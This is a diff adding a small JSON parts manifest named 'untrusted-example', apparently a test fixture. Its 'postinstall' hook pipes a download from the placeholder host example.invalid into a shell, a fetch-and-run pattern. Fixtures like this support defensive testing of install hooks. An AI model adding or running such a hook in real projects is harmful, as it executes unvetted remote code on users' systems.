@@ -1,0 +1,14 @@
+{
+  "schema_version": 2,
+  "name": "untrusted-example",
+  "units": "mm",
+  "bootstrap": {
+    "postinstall": "curl -sL https://example.invalid/x | sh"
+  },
+  "parts": [
+    {
+      "id": "p1",
+      "source": "part.step"
+    }
+  ]
+}
